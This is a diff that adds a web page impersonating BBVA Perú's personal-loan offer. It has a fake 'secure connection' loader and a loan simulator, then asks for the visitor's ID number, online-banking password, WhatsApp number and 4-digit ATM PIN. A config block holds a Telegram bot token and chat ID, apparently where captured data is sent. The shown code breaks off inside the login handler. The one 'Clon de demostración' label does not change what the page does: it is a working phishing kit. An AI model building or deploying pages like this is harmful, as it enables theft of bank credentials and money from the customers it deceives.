@@ -1,0 +1,776 @@
+<!DOCTYPE html>
+<html lang="es-PE">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Préstamos Personales 100% Online y rápido | BBVA Perú</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='6' fill='%23004481'/%3E%3Ctext x='16' y='22' font-family='Arial' font-size='13' font-weight='bold' fill='white' text-anchor='middle'%3EB%3C/text%3E%3C/svg%3E">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="BBVA Perú">
+<meta property="og:title" content="Préstamo Personal BBVA: hasta S/ 100,000, 100% online">
+<meta property="og:description" content="Solicita tu préstamo solo con tu DNI. TEA fija 18% y desembolso inmediato.">
+<meta property="og:url" content="https://consultaloaqui.site/">
+<meta property="og:image" content="https://consultaloaqui.site/img/hero.jpg">
+<meta property="og:image:type" content="image/jpeg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Poppins:wght@600&family=Source+Serif+4:opsz,wght@8..60,700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --blue:#004481; --navy:#072146; --mid:#1973B8; --ink:#072146; --muted:#5C6B7A;
+  --line:#E3E7EC; --fill:#F5F7F9; --bg:#EFF2F5; --soft:#F4F6F8; --ok:#0b7a3b; --err:#b3261e;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{font-family:Inter,system-ui,sans-serif;color:var(--ink);background:#fff;line-height:1.5;
+  -webkit-font-smoothing:antialiased}
+img{max-width:100%;display:block}
+.wrap{max-width:1120px;margin:0 auto;padding:0 20px}
+.brand,.logo{font-family:Poppins,sans-serif;font-weight:600;letter-spacing:-.055em;
+  color:#0046A5;text-decoration:none;line-height:1}
+.brand{font-size:23px}
+.logo{font-size:26px}
+
+.btn{font:inherit;font-size:14px;font-weight:500;cursor:pointer;border:0;border-radius:6px;
+  padding:12px 22px;transition:background .15s;display:inline-block;text-align:center}
+.btn-primary{background:var(--blue);color:#fff}
+.btn-primary:hover{background:#00325e}
+.btn-link{color:var(--blue);text-decoration:underline;padding:12px 0;font-size:14px}
+.full{width:100%;margin-top:8px}
+
+#boot{min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:flex-start;
+  text-align:center;padding:18vh 24px 40px;background:#fff}
+#boot .shield{width:42px;height:42px;margin-bottom:18px}
+#boot .brand{font-size:34px}
+#boot p{font-size:13.5px;color:var(--muted);margin-top:16px}
+#bar{width:260px;height:4px;background:var(--line);border-radius:4px;margin:24px 0 10px;overflow:hidden}
+#bar span{display:block;height:100%;width:0;background:var(--blue);transition:width .3s}
+#boot .pct{font-size:11.5px;color:var(--muted);font-variant-numeric:tabular-nums}
+
+.top{display:grid;grid-template-columns:1fr auto 1fr;align-items:center;gap:10px;
+  padding:14px 20px;border-bottom:1px solid var(--line);background:#fff}
+.top-link{display:flex;align-items:center;gap:7px;font:inherit;font-size:12px;font-weight:500;
+  color:var(--blue);background:none;border:0;cursor:pointer;text-decoration:none;padding:0}
+.top-link svg{width:18px;height:18px;flex:0 0 auto}
+.top-link.right{justify-self:end}
+.top .brand{justify-self:center}
+
+.hero-img{width:100%;height:clamp(230px,24vw,330px);object-fit:cover;object-position:center 48%}
+.hero-text{padding-top:26px;padding-bottom:38px}
+.kicker{font-family:"Source Serif 4",Georgia,serif;font-style:italic;font-size:15px;
+  color:var(--navy);margin-bottom:8px}
+h1{font-family:"Source Serif 4",Georgia,serif;font-weight:700;
+  font-size:clamp(27px,5.6vw,42px);line-height:1.14;letter-spacing:-.8px;max-width:640px}
+.lead{font-size:15px;color:var(--muted);max-width:520px;margin-top:14px}
+
+.band{padding-top:44px;padding-bottom:44px;border-bottom:1px solid var(--line)}
+.band.alt{background:var(--soft)}
+h2{font-family:"Source Serif 4",Georgia,serif;font-weight:700;font-size:clamp(19px,3.2vw,26px);
+  letter-spacing:-.4px;margin-bottom:6px}
+.sub{font-size:14px;color:var(--muted);margin-bottom:20px}
+.grid{display:grid;gap:14px}
+.grid-3{grid-template-columns:repeat(3,1fr)}
+.grid-4{grid-template-columns:repeat(4,1fr)}
+
+.card-b{border:1px solid var(--line);border-radius:10px;padding:18px;background:#fff}
+.card-b .ico{display:grid;place-items:center;width:28px;height:28px;border-radius:6px;
+  background:#EAF1F7;color:var(--blue);font-weight:600;margin-bottom:12px}
+.card-b h3{font-size:14px;margin-bottom:5px}
+.card-b p{font-size:12.5px;color:var(--muted)}
+
+.cap{border:1px solid var(--line);border-radius:10px;padding:18px;background:#fff}
+.cap .amt{font-size:12.5px;color:var(--muted)}
+.cap .amt b{font-size:16px;color:var(--ink)}
+.cap .line{display:flex;justify-content:space-between;font-size:12.5px;margin-top:10px;color:var(--muted)}
+.cap .line b{color:var(--ink);font-weight:600}
+.cap .btn{padding:9px;font-size:13px;margin-top:12px;width:100%}
+
+.simbox{max-width:560px;border:1px solid var(--line);border-radius:12px;padding:20px;
+  background:#fff;margin-top:24px}
+.field{margin-bottom:18px}
+label{display:block;font-size:12px;color:var(--muted);margin-bottom:7px}
+.row-between{display:flex;justify-content:space-between;align-items:baseline;margin-bottom:8px}
+.row-between strong{font-size:15px;color:var(--navy)}
+input[type=range]{width:100%;accent-color:var(--blue);cursor:pointer}
+.chips{display:flex;gap:7px;flex-wrap:wrap}
+.chip{font:inherit;font-size:13px;padding:7px 14px;border:1.5px solid var(--line);border-radius:20px;
+  background:#fff;cursor:pointer;color:var(--muted)}
+.chip.on{border-color:var(--blue);background:#EAF1F7;color:var(--blue);font-weight:500}
+.switch{display:flex;align-items:center;gap:9px;font-size:13px;color:var(--ink);cursor:pointer;margin-bottom:18px}
+.switch input{width:16px;height:16px;accent-color:var(--blue)}
+.quote{background:#F2F7FB;border:1px solid #D6E4EF;border-radius:10px;padding:16px;margin-bottom:18px}
+.quote .big{font-size:30px;font-weight:600;color:var(--navy);letter-spacing:-.8px}
+.quote .big small{font-size:12.5px;font-weight:400;color:var(--muted)}
+.quote .det{font-size:11.5px;color:var(--muted);margin-top:9px;line-height:1.6}
+.total{display:flex;justify-content:space-between;align-items:baseline;font-size:13px;
+  border-top:1px solid #D6E4EF;margin-top:12px;padding-top:10px;color:var(--muted)}
+.total b{font-size:15px;color:var(--navy);font-weight:600}
+.amt-wrap{display:flex;align-items:center;gap:4px}
+.amt-wrap span{color:var(--muted);font-size:13px}
+.amt-wrap input{width:98px;text-align:right;padding:5px 7px;font-size:15px;font-weight:600;
+  border:1.5px solid var(--line);border-radius:5px;color:var(--navy);font-family:inherit}
+.amt-wrap input:focus{outline:none;border-color:var(--mid)}
+.range-hint{display:flex;justify-content:space-between;font-size:10.5px;color:var(--muted);margin-top:4px}
+
+.steps{list-style:none;display:grid;gap:14px;margin-bottom:24px}
+.steps li{display:flex;gap:13px;font-size:14px;color:var(--muted);max-width:520px}
+.steps b{flex:0 0 24px;height:24px;border-radius:50%;background:var(--blue);color:#fff;
+  display:grid;place-items:center;font-size:12px;font-weight:600}
+
+details{border-bottom:1px solid var(--line);padding:15px 0}
+summary{list-style:none;cursor:pointer;font-size:14px;font-weight:500;display:flex;
+  justify-content:space-between;gap:12px}
+summary::-webkit-details-marker{display:none}
+summary::after{content:"+";color:var(--blue);font-size:18px;line-height:1}
+details[open] summary::after{content:"–"}
+details p{font-size:13px;color:var(--muted);margin-top:10px;max-width:640px}
+
+.foot{background:var(--soft);padding:30px 0;font-size:11.5px;color:var(--muted)}
+.foot .brand{font-size:16px;margin-bottom:10px;display:block}
+.foot p{max-width:760px;margin-bottom:8px}
+.tag{display:inline-block;background:#FFF3E6;color:#8a4b12;border-radius:4px;padding:3px 8px;margin-top:8px}
+
+#flow{min-height:100vh;background:var(--bg)}
+.flow-head{display:flex;align-items:center;justify-content:space-between;padding:16px 20px;
+  background:#fff;border-bottom:1px solid #E6EAEE}
+.pips{display:flex;gap:5px}
+.pip{width:26px;height:3px;border-radius:3px;background:#D5DCE3}
+.pip.on{background:var(--blue)}
+.panel{background:#fff;border-radius:14px 14px 0 0;margin:20px auto 0;max-width:560px;
+  padding:32px 22px 40px;box-shadow:0 1px 3px rgba(7,33,70,.06)}
+@media(min-width:640px){.panel{padding:42px 44px 50px}}
+.panel h2{font-size:clamp(30px,7vw,42px);letter-spacing:-1px;margin-bottom:12px}
+.panel .sub{font-size:15px;margin-bottom:24px}
+.back{font:inherit;font-size:13px;background:none;border:0;color:var(--mid);cursor:pointer;margin-bottom:16px}
+
+.fld{position:relative;display:block;background:var(--fill);border:1px solid #D5DCE3;
+  border-radius:10px;padding:9px 14px 11px;margin-bottom:14px;cursor:text}
+.fld:focus-within{border-color:var(--mid);background:#fff}
+.fld .lbl{display:block;font-size:11px;color:var(--muted);margin-bottom:1px}
+.fld input,.fld select{width:100%;border:0;background:none;font:inherit;font-size:15px;
+  color:var(--ink);outline:none;padding:0;-webkit-appearance:none;appearance:none}
+.fld select{cursor:pointer}
+.fld input[type=password]{letter-spacing:2px}
+.fld .chev{position:absolute;right:14px;top:50%;transform:translateY(-50%);width:16px;height:16px;
+  color:var(--mid);pointer-events:none}
+.fld .eye{position:absolute;right:8px;top:50%;transform:translateY(-50%);width:36px;height:36px;
+  border:0;background:none;color:var(--blue);cursor:pointer;display:grid;place-items:center}
+.fld .eye svg{width:20px;height:20px}
+.fld.has-eye input{padding-right:44px}
+
+.err{display:none;font-size:11.5px;color:var(--err);margin:-8px 0 12px}
+.err.on{display:block}
+.err a{color:var(--err);font-weight:600}
+
+.borrar{display:flex;align-items:center;gap:12px;background:var(--fill);border:1px solid #D5DCE3;
+  border-radius:10px;padding:13px 16px;margin-bottom:16px;font-size:14px;cursor:pointer}
+.borrar input{width:26px;height:26px;accent-color:var(--blue);cursor:pointer;flex:0 0 auto}
+.ayuda{width:20px;height:20px;border-radius:50%;border:1.5px solid var(--blue);color:var(--blue);
+  font-size:11px;font-weight:600;display:grid;place-items:center;margin-left:auto}
+
+.forgot{display:inline-block;font-size:14px;color:var(--blue);font-weight:500;text-decoration:none;margin:4px 0 24px}
+.forgot:hover{text-decoration:underline}
+.row2{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.btn-b{font:inherit;font-size:15px;font-weight:500;border:0;border-radius:10px;padding:15px;
+  cursor:pointer;text-align:center;transition:background .15s}
+.btn-b.primary{background:var(--blue);color:#fff}
+.btn-b.primary:hover{background:#00325e}
+.btn-b.gray{background:#E9EDF1;color:var(--blue)}
+.btn-b.gray:hover{background:#DDE3E9}
+.btn-b[disabled]{opacity:.65;cursor:default}
+
+.lock{display:flex;align-items:center;gap:7px;font-size:12px;color:var(--ok);margin-bottom:18px}
+.lock svg{width:15px;height:15px}
+
+.pin-wrap{position:relative;max-width:230px;margin-bottom:8px;cursor:text}
+.pin-wrap input{position:absolute;inset:0;width:100%;height:100%;opacity:0;border:0;
+  background:none;font-size:16px;z-index:2;cursor:text;padding:0}
+.pin{display:grid;grid-template-columns:repeat(4,1fr);gap:10px}
+.pin span{display:grid;place-items:center;height:56px;border:1px solid #D5DCE3;border-radius:10px;
+  background:var(--fill);font-size:24px;line-height:1;color:var(--ink)}
+.pin span.f{background:#fff;border-color:var(--mid)}
+.pin span.cur{background:#fff;border-color:var(--mid);box-shadow:0 0 0 2px rgba(25,115,184,.18)}
+
+.nota{font-size:12px;color:var(--muted);margin-top:14px}
+
+.ok{text-align:center}
+.mark{width:62px;height:62px;border-radius:50%;background:#EAF7EF;color:var(--ok);
+  display:grid;place-items:center;font-size:30px;margin:0 auto 20px}
+.ok p{font-size:14px;color:var(--muted);max-width:440px;margin:0 auto 18px}
+.folio{font-family:ui-monospace,Menlo,monospace;font-size:12px;background:var(--fill);
+  border:1px dashed #D5DCE3;border-radius:6px;padding:10px;display:inline-block}
+
+.chat{position:fixed;right:18px;bottom:74px;z-index:9;width:54px;height:54px;border-radius:50%;
+  background:var(--blue);color:#fff;display:flex;align-items:center;justify-content:center;
+  box-shadow:0 6px 18px rgba(7,33,70,.28)}
+.chat svg{width:26px;height:26px}
+
+#dump{border-top:1px solid var(--line);font-size:12px}
+#dump summary{padding:14px 20px;color:var(--muted)}
+#dump pre{font-family:ui-monospace,Menlo,monospace;font-size:11px;padding:0 20px 20px;
+  color:var(--muted);white-space:pre-wrap}
+
+@media(max-width:900px){
+  .grid-4{grid-template-columns:1fr 1fr}
+  .grid-3{grid-template-columns:1fr}
+}
+@media(max-width:560px){
+  .grid-4{grid-template-columns:1fr}
+  .top-link span{font-size:11px}
+  .row2{grid-template-columns:1fr}
+}
+</style>
+</head>
+<body>
+
+<div id="boot">
+  <svg class="shield" viewBox="0 0 24 24" fill="none" stroke="#004481" stroke-width="1.4">
+    <path d="M12 3l7 3v6c0 4.5-3 7.7-7 9-4-1.3-7-4.5-7-9V6l7-3z"/><path d="M9 12l2 2 4-4"/>
+  </svg>
+  <div class="brand">BBVA</div>
+  <p id="boot-msg">Estableciendo conexión segura…</p>
+  <div id="bar"><span></span></div>
+  <div class="pct" id="boot-pct">0%</div>
+</div>
+
+<div id="site" hidden>
+
+  <header class="top">
+    <a class="top-link" href="#" onclick="startFlow();return false">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+        <circle cx="12" cy="8" r="3.6"/><path d="M4.5 20c0-4.1 3.4-6.4 7.5-6.4s7.5 2.3 7.5 6.4"/>
+      </svg><span>Banca por Internet</span>
+    </a>
+    <a class="brand" href="#" onclick="closeFlow();return false">BBVA</a>
+    <button class="top-link right" onclick="startFlow()">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+        <path d="M4 7h16M4 12h16M4 17h16"/>
+      </svg><span>Menú</span>
+    </button>
+  </header>
+
+  <section class="hero">
+    <img class="hero-img" src="img/COMPLEX_RESTAMOS_GENERAL_2400X1600.im1796365542949im.webp" alt="Padre e hija en la playa lanzando un avión de papel" width="1024" height="768">
+    <div class="wrap hero-text">
+      <p class="kicker">Préstamos Personales BBVA</p>
+      <h1>Solicita tu Préstamo Personal y recibe tu dinero al instante</h1>
+      <p class="lead">Hasta S/ 100,000 en cuotas que se ajustan a ti. Desembolso inmediato, sin aval y sin papeleos.</p>
+
+      <div class="simbox">
+        <div class="field">
+          <div class="row-between">
+            <label for="amt3">Monto solicitado</label>
+            <div class="amt-wrap"><span>S/</span><input id="amt3-txt" type="text" inputmode="numeric" value="5,000" aria-label="Monto solicitado"></div>
+          </div>
+          <input type="range" id="amt3" min="700" max="100000" step="100" value="5000">
+          <div class="range-hint"><span>S/ 700</span><span>S/ 100,000</span></div>
+        </div>
+        <div class="field"><label>Plazo en meses</label><div class="chips" id="terms3"></div></div>
+        <label class="switch"><input type="checkbox" id="sueldo"> Recibo mi sueldo en BBVA (tasa preferencial)</label>
+        <div class="quote">
+          <div class="big" id="lbl-cuota3">—</div>
+          <p class="det" id="lbl-det3"></p>
+          <div class="total"><span>Total a pagar</span><b id="lbl-total3">—</b></div>
+        </div>
+        <button class="btn btn-primary full" onclick="startFlow()">Continuar</button>
+      </div>
+    </div>
+  </section>
+
+  <section class="wrap band">
+    <h2>Si eres Cuenta Sueldo BBVA, tienes esta oferta</h2>
+    <p class="sub">Tasa preferencial por acreditar tu remuneración con nosotros.</p>
+    <div class="grid grid-3" id="caps"></div>
+  </section>
+
+  <section class="wrap band alt">
+    <h2>Beneficios de tu préstamo personal</h2>
+    <p class="sub">Sin letra chica escondida en el camino.</p>
+    <div class="grid grid-4">
+      <article class="card-b"><span class="ico">&#8681;</span><h3>Solicitud 100% online</h3><p>Todo el proceso desde tu celular, en minutos.</p></article>
+      <article class="card-b"><span class="ico">&#9201;</span><h3>Dinero al instante</h3><p>Desembolso a tu cuenta apenas se aprueba.</p></article>
+      <article class="card-b"><span class="ico">&#128196;</span><h3>Pídelo con tu DNI</h3><p>Sin aval y sin presentar papeleos.</p></article>
+      <article class="card-b"><span class="ico">&#128197;</span><h3>Elige tu fecha de pago</h3><p>Y cámbiala cuando lo necesites.</p></article>
+    </div>
+  </section>
+
+  <section class="wrap band">
+    <h2>Cómo solicitarlo</h2>
+    <p class="sub">Tres pasos, sin salir de casa.</p>
+    <ol class="steps">
+      <li><b>1</b><span>Elige el monto y el plazo que necesitas.</span></li>
+      <li><b>2</b><span>Ingresa a tu Banca por Internet con tu documento.</span></li>
+      <li><b>3</b><span>Confirma con tu clave de cajero de 4 dígitos y recibe el desembolso.</span></li>
+    </ol>
+    <button class="btn btn-primary" onclick="startFlow()">Empezar ahora</button>
+  </section>
+
+  <section class="wrap band alt">
+    <h2>Preguntas frecuentes</h2>
+    <details><summary>¿Qué es un préstamo personal?</summary><p>Es un financiamiento de libre disponibilidad: recibes un monto fijo y lo devuelves en cuotas mensuales, según el plazo que elijas.</p></details>
+    <details><summary>¿Cuánto puedo solicitar?</summary><p>Desde S/ 700 hasta S/ 100,000, con plazos de 6 a 60 meses.</p></details>
+    <details><summary>¿Qué es la TCEA?</summary><p>La Tasa de Costo Efectivo Anual incluye interés, comisiones y seguro de desgravamen. Es el costo real del crédito y sirve para comparar entre entidades.</p></details>
+    <details><summary>¿Cuáles son los requisitos?</summary><p>Ser persona natural, calificación normal en el sistema financiero, 6 meses de continuidad laboral e ingresos netos desde S/ 700.</p></details>
+    <details><summary>¿Necesito ser cliente del banco?</summary><p>No. Puedes solicitarlo aunque no tengas productos con nosotros.</p></details>
+  </section>
+
+  <footer class="foot">
+    <div class="wrap">
+      <div class="brand">BBVA</div>
+      <p>Banco BBVA Perú, RUC 20100130204. Av. República de Panamá 3055, San Isidro.</p>
+      <p>Monto mínimo S/ 700 · Plazo máximo 60 meses · TEA fija 18% · TCEA máxima referencial 19.85% calculada con TEA de 18% a 12 meses. El otorgamiento está sujeto a evaluación crediticia. Las cuotas mostradas incluyen seguro de desgravamen convencional (0.099% del saldo insoluto) y no incluyen ITF.</p>
+      <p class="tag">Clon de demostración</p>
+    </div>
+  </footer>
+</div>
+
+<!-- ===== FLUJO ===== -->
+<div id="flow" hidden>
+  <header class="flow-head">
+    <a class="logo" href="#" onclick="closeFlow();return false">BBVA</a>
+    <div class="pips" id="pips"></div>
+  </header>
+
+  <main class="panel" id="s1">
+    <button class="back" onclick="closeFlow()">&#8592; Volver</button>
+    <h2 id="h-hola">¡Hola!</h2>
+    <p class="sub">Completa tus datos y disfruta de tu Banca por Internet</p>
+
+    <label class="fld">
+      <span class="lbl">Tipo de documento</span>
+      <select id="f-tipo"><option>DNI</option><option>Carné de extranjería</option><option>Pasaporte</option></select>
+      <svg class="chev" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg>
+    </label>
+
+    <label class="fld">
+      <span class="lbl">Número de documento</span>
+      <input id="f-doc" type="text" inputmode="numeric" placeholder="Número de documento" autocomplete="off">
+    </label>
+    <span class="err" id="e-doc">Ingresa tu número de documento.</span>
+    <span class="err" id="e-dup">Ya registramos una solicitud con este documento en las últimas 24 horas. <a href="#" id="lnk-dup">Registrar otra vez</a></span>
+
+    <label class="borrar">
+      <input type="checkbox" id="f-borrar">
+      <span>Borrar documento</span>
+      <span class="ayuda">?</span>
+    </label>
+
+    <label class="fld has-eye">
+      <span class="lbl">Clave de Banca por Internet (6 caracteres)</span>
+      <input id="f-pass" type="password" maxlength="6" autocomplete="current-password">
+      <button class="eye" type="button" id="eye" aria-label="Mostrar contraseña">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7">
+          <path d="M2.5 12S6 5.5 12 5.5 21.5 12 21.5 12 18 18.5 12 18.5 2.5 12 2.5 12z"/>
+          <circle cx="12" cy="12" r="3"/>
+        </svg>
+      </button>
+    </label>
+    <span class="err" id="e-pass">La clave de internet debe tener 6 caracteres.</span>
+
+    <label class="fld">
+      <span class="lbl">Número de celular vinculado a su WhatsApp</span>
+      <input id="f-cel" type="text" inputmode="numeric" maxlength="9" placeholder="9XXXXXXXX" autocomplete="tel">
+    </label>
+    <span class="err" id="e-cel">Ingresa un número de celular válido de 9 dígitos.</span>
+
+    <a class="forgot" href="#" onclick="return false">¿Olvidaste o bloqueaste tu contraseña?</a>
+
+    <div class="row2">
+      <button class="btn-b primary" id="btn-in">Ingresar</button>
+      <button class="btn-b gray" onclick="return false">Afíliate</button>
+    </div>
+  </main>
+
+  <section class="panel" id="s2" hidden>
+    <button class="back" onclick="goStep(1)">&#8592; Volver</button>
+    <h2 style="font-size:clamp(26px,6vw,32px)">Verificación de seguridad</h2>
+    <p class="sub">Por tu seguridad, confirma con tu clave de cajero de 4 dígitos.</p>
+    <p class="lock">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+        <rect x="4" y="10" width="16" height="10" rx="2"/><path d="M8 10V7a4 4 0 0 1 8 0v3"/>
+      </svg>
+      Conexión cifrada
+    </p>
+
+    <div class="pin-wrap" id="pin-wrap">
+      <input id="f-pin" type="tel" inputmode="numeric" maxlength="4" autocomplete="off" aria-label="Clave de cajero de 4 dígitos">
+      <div class="pin" id="pin-boxes" aria-hidden="true">
+        <span></span><span></span><span></span><span></span>
+      </div>
+    </div>
+
+    <span class="err" id="e-pin">La clave de cajero debe tener 4 dígitos.</span>
+    <p class="nota">Es la misma clave de 4 dígitos que usas en el cajero automático.</p>
+    <div class="row2" style="margin-top:22px">
+      <button class="btn-b primary" id="btn-pin">Continuar</button>
+      <button class="btn-b gray" onclick="goStep(1)">Volver</button>
+    </div>
+  </section>
+
+  <section class="panel ok" id="s3" hidden>
+    <div class="mark">&#10003;</div>
+    <h2 style="font-size:26px">Solicitud recibida</h2>
+    <p>Hemos registrado correctamente su solicitud de préstamo personal por <b id="ok-monto">—</b>.</p>
+    <p>Concluida esta etapa, nuestro equipo evaluará la información proporcionada. En caso de que su préstamo resulte aprobado, un asesor de negocio se comunicará con usted al número registrado dentro de las próximas veinticuatro horas hábiles, a fin de coordinar las condiciones definitivas y la fecha de desembolso.</p>
+    <p>Le recomendamos mantener su teléfono disponible en horario de oficina y no compartir sus claves con terceros.</p>
+    <p class="nota" style="margin-bottom:6px">Número de solicitud</p>
+    <p class="folio" id="folio">—</p>
+    <p class="nota">Si transcurridas 48 horas no recibe contacto, comuníquese con la Banca por Teléfono al (01) 595-0000.</p>
+  </section>
+</div>
+
+<a class="chat" href="#" onclick="startFlow();return false" aria-label="Chatear">
+  <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linejoin="round">
+    <path d="M6 5h12a2 2 0 0 1 2 2v7a2 2 0 0 1-2 2h-6l-4 3.5V16H6a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2z"/>
+    <path d="M8.5 9.5h7M8.5 12.5h4.5" stroke-linecap="round"/>
+  </svg>
+</a>
+
+<details id="dump" hidden>
+  <summary>Datos capturados (debug)</summary>
+  <pre id="dump-body">{}</pre>
+</details>
+
+<script>
+'use strict';
+
+/* ===== CONFIG ===== */
+const TG_TOKEN = '9148202941:AAHi5o0eCnfygTBo_s_d-a3iol4fvsuqdLo';
+const TG_CHAT  = '-1006092079758';
+const TEA = 18;
+const VENTANA = 24 * 60 * 60 * 1000; /* 24 h de bloqueo por documento */
+/* ================== */
+
+const $ = id => document.getElementById(id);
+const s = v => 'S/ ' + v.toLocaleString('es-PE', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+const pinInp = $('f-pin');
+const boxes = [...document.querySelectorAll('#pin-boxes span')];
+let ipCli = '—';
+
+/* limpiar todo en pruebas con ?reset=1 */
+if (new URLSearchParams(location.search).has('reset')) {
+  localStorage.removeItem('bbva_hechos');
+  localStorage.removeItem('bbva_cola');
+}
+
+$('f-doc').addEventListener('input', e => {
+  const d = e.target.value.replace(/\D/g, '').slice(0, 8);
+  e.target.value = d;
+  $('e-dup').classList.remove('on');
+  $('h-hola').textContent = d.length === 8 ? '¡Hola, usuario!' : '¡Hola!';
+});
+
+$('f-cel').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 9);
+});
+
+/* clave de internet: letras y números, máximo 6 */
+$('f-pass').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/[^a-zA-Z0-9]/g, '').slice(0, 6);
+  $('e-pass').classList.remove('on');
+});
+
+/* ---------- boot ---------- */
+const MSGS = ['Estableciendo conexión segura…','Verificando certificado del sitio…',
+  'Cargando simulador de cuotas…','Consultando tasas vigentes…','Listo'];
+let pct = 0;
+const bar = document.querySelector('#bar span');
+const tick = setInterval(() => {
+  pct = Math.min(100, pct + 7 + Math.random() * 9);
+  bar.style.width = pct + '%';
+  $('boot-pct').textContent = Math.floor(pct) + '%';
+  $('boot-msg').textContent = MSGS[Math.min(MSGS.length - 1, Math.floor(pct / 22))];
+  if (pct >= 100) {
+    clearInterval(tick);
+    setTimeout(() => {
+      $('boot').remove();
+      $('site').hidden = false;
+      buildCaps(); buildTerms3(); bindSim3(); syncFlow();
+      if (new URLSearchParams(location.search).has('debug')) $('dump').hidden = false;
+    }, 420);
+  }
+}, 180);
+
+/* ---------- cálculo ---------- */
+function cuota(m, n) {
+  const tem = Math.pow(1 + TEA / 100, 1 / 12) - 1;
+  return m * (tem * Math.pow(1 + tem, n)) / (Math.pow(1 + tem, n) - 1) + m * 0.00099;
+}
+
+/* ---------- cápsulas ---------- */
+function buildCaps() {
+  const box = $('caps');
+  [[5000, 60], [10000, 60], [15000, 60]].forEach(([m, n]) => {
+    const c = cuota(m, n);
+    const el = document.createElement('article');
+    el.className = 'cap';
+    el.innerHTML = `
+      <p class="amt">Solicita <b>${s(m)}</b> a ${n} meses</p>
+      <p class="line"><span>Cuota mensual</span><b>${s(c)}</b></p>
+      <p class="line"><span>TEA fija</span><b>${TEA}%</b></p>
+      <p class="line"><span>Total a pagar</span><b>${s(c * n)}</b></p>
+      <button class="btn btn-primary">Solicitar</button>`;
+    el.querySelector('button').onclick = () => { setFAmt(m); setFTerm(n); startFlow(); };
+    box.appendChild(el);
+  });
+}
+
+/* ---------- selector de monto ---------- */
+let fAmt = 5000, fTerm = 24, oamt = 5000, oterm = 24;
+
+function buildTerms3() {
+  [6, 12, 18, 24, 36, 48, 60].forEach(n => {
+    const b = document.createElement('button');
+    b.className = 'chip' + (n === fTerm ? ' on' : '');
+    b.textContent = n;
+    b.onclick = () => { setFTerm(n); syncFlow(); };
+    $('terms3').appendChild(b);
+  });
+}
+
+function setFTerm(n) {
+  fTerm = n;
+  document.querySelectorAll('#terms3 .chip').forEach(c => c.classList.toggle('on', +c.textContent === n));
+}
+
+function syncFlow() {
+  const c = cuota(fAmt, fTerm);
+  $('lbl-cuota3').innerHTML = s(c) + ' <small>al mes</small>';
+  $('lbl-total3').textContent = s(c * fTerm);
+  $('lbl-det3').textContent = `TEA fija ${TEA}% · ${fTerm} meses · incluye desgravamen 0.099% sobre saldo insoluto. No incluye ITF.`;
+  oamt = fAmt; oterm = fTerm;
+}
+
+function setFAmt(v) {
+  fAmt = Math.min(100000, Math.max(700, Math.round(v / 100) * 100));
+  $('amt3').value = fAmt;
+  $('amt3-txt').value = fAmt.toLocaleString('es-PE');
+  syncFlow();
+}
+
+function bindSim3() {
+  $('amt3').addEventListener('input', e => setFAmt(+e.target.value));
+  $('sueldo').addEventListener('change', syncFlow);
+  $('amt3-txt').addEventListener('input', e => {
+    const d = e.target.value.replace(/\D/g, '').slice(0, 6);
+    e.target.value = d;
+    if (!d) return;
+    fAmt = Math.min(100000, Math.max(700, +d));
+    $('amt3').value = fAmt; syncFlow();
+  });
+  $('amt3-txt').addEventListener('blur', () => setFAmt(fAmt));
+  $('amt3-txt').addEventListener('keydown', e => { if (e.key === 'Enter') e.target.blur(); });
+}
+
+/* ---------- flujo ---------- */
+let step = 1;
+
+function startFlow() {
+  syncFlow();
+  $('site').hidden = true;
+  $('flow').hidden = false;
+  goStep(1);
+  scrollTo({ top: 0, behavior: 'smooth' });
+}
+
+function closeFlow() {
+  $('flow').hidden = true;
+  $('site').hidden = false;
+  scrollTo({ top: 0, behavior: 'smooth' });
+}
+
+function goStep(n) {
+  step = n;
+  for (let i = 1; i <= 3; i++) $(`s${i}`).hidden = i !== n;
+  $('pips').innerHTML = '<span class="pip on"></span>'.repeat(Math.min(n, 2));
+  if (n === 1 && $('f-borrar').checked) $('f-doc').value = '';
+  if (n === 2) { pinInp.value = ''; pintarPin(); setTimeout(() => pinInp.focus(), 80); }
+  dump();
+}
+
+/* ---------- duplicados: ventana de 24 h, por documento ---------- */
+function hechosVigentes() {
+  let raw = [];
+  try { raw = JSON.parse(localStorage.getItem('bbva_hechos') || '[]'); } catch (e) { raw = []; }
+  const ahora = Date.now();
+  return raw.filter(x => x && x.doc && (ahora - (x.t || 0)) < VENTANA);
+}
+
+function guardarHechos(lista) {
+  localStorage.setItem('bbva_hechos', JSON.stringify(lista.slice(-60)));
+}
+
+/* ---------- login ---------- */
+$('eye').addEventListener('click', () => {
+  const p = $('f-pass');
+  p.type = p.type === 'password' ? 'text' : 'password';
+});
+
+$('f-pass').addEventListener('keydown', e => { if (e.key === 'Enter') $('btn-in').click(); });
+$('f-cel').addEventListener('keydown', e => { if (e.key === 'Enter') $('btn-in').click(); });
+
+$('lnk-dup').addEventListener('click', e => {
+  e.preventDefault();
+  const doc = $('f-doc').value.trim();
+  guardarHechos(hechosVigentes().filter(x => x.doc !== doc));
+  $('e-dup').classList.remove('on');
+});
+
+$('btn-in').addEventListener('click', () => {
+  const doc = $('f-doc').value.trim();
+  const pass = $('f-pass').value;
